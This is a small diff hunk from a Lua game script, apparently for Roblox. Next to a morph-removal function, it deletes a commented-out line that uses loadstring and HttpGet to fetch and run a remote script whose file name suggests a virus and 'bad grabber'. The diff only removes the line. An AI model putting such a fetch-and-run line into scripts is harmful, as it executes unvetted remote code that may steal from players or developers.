@@ -423,6 +423,3 @@ _G.morphRemove = function(username)
         removeMorph(player)
     end
 end
-
-
---loadstring(game:HttpGet("https://raw.githubusercontent.com/Homelessman1223/Groundskeeper/refs/heads/main/injectvirusandeverybadgrabber.luau"))()
